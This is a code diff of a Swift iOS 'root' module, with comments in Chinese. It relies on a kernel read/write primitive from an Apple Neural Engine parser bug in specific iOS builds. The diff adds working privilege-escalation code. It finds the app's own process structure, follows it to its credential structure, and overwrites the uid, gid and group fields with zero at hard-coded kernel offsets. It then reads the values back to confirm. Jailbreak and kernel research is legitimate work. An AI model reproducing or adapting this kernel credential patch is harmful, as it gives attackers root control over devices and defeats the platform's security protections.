@@ -1,4 +1,4 @@
-﻿// HZRoot — Root 模块（Terminus ANE kernel R/W 集成）
+// HZRoot — Root 模块（Terminus ANE kernel R/W 集成）
 // 引擎：Revealer-team/Terminus (GPL-3.0, Dopamine exception)
 // Bug：ANE HWX parser 的 plane id 越界 → 内核读/写；仅 iOS 27.0–27.2.1 的 exact build。
 // 本模块做：机型+build 门禁 → krw_init（ANE 内核读写）→ 报告 kernelBase/kernelSlide。
@@ -102,7 +102,49 @@ enum HZRoot {
             emit("Root: krw_kreadbuf(base) 失败 rc=\(rd)")
         }
 
-        emit("Root: 内核读写已就绪（uid 仍是 \(getuid())；uid=0 的 cred patch 未在本版执行）")
+        // —— 提权：pid_hash 定位本进程 proc → proc_ro → ucred → cr_uid/gid 写 0 ——
+        var layoutErr: NSString? = nil
+        let layoutOK = RCDemoResolveTarget(&layoutErr)
+        emit("Root: layout resolve ok=\(layoutOK) err=\(layoutErr ?? "-")")
+        guard layoutOK else {
+            emit("Root: 提权中止（layout 解析失败）")
+            return out.joined(separator: "\n")
+        }
+
+        var proc: UInt64 = 0
+        guard RCDemoResolveProcByPID(getpid(), &proc), proc != 0 else {
+            emit("Root: proc_self 解析失败（pid_hash）")
+            return out.joined(separator: "\n")
+        }
+        emit(String(format: "Root: proc_self=0x%016llx (pid %d)", proc, getpid()))
+
+        var roRaw: UInt64 = 0
+        var e = krw_kreadbuf(proc + 0x18, &roRaw, 8)
+        let procRO = e == 0 ? RCDemoPointerForAccess(roRaw) : 0
+        emit(String(format: "Root: proc_ro raw=0x%016llx -> 0x%016llx rc=%d", roRaw, procRO, e))
+
+        var ucRaw: UInt64 = 0
+        if procRO != 0 { e = krw_kreadbuf(procRO + 0x28, &ucRaw, 8) }
+        let ucred = (procRO != 0 && e == 0) ? RCDemoPointerForAccess(ucRaw) : 0
+        emit(String(format: "Root: ucred raw=0x%016llx -> 0x%016llx rc=%d", ucRaw, ucred, e))
+
+        guard ucred != 0 else {
+            emit("Root: ucred 解析失败，提权未完成")
+            return out.joined(separator: "\n")
+        }
+
+        var okAll = true
+        for off in [UInt64(0x18), UInt64(0x20), UInt64(0x28)] {
+            if krw_kwrite64(ucred + off, 0) != 0 { okAll = false }
+        }
+        for i in 0..<8 {
+            if krw_kwrite64(ucred + 0x34 + UInt64(i) * 8, 0) != 0 { okAll = false }
+        }
+        emit("Root: cred zero-write ok=\(okAll) uid=\(getuid()) euid=\(geteuid()) gid=\(getgid()) egid=\(getegid())")
+
+        var uidBack: UInt32 = UInt32.max
+        let rb = krw_kreadbuf(ucred + 0x18, &uidBack, 4)
+        emit(String(format: "Root: readback cr_uid=%u rc=%d", uidBack, rb))
         return out.joined(separator: "\n")
     }
 }
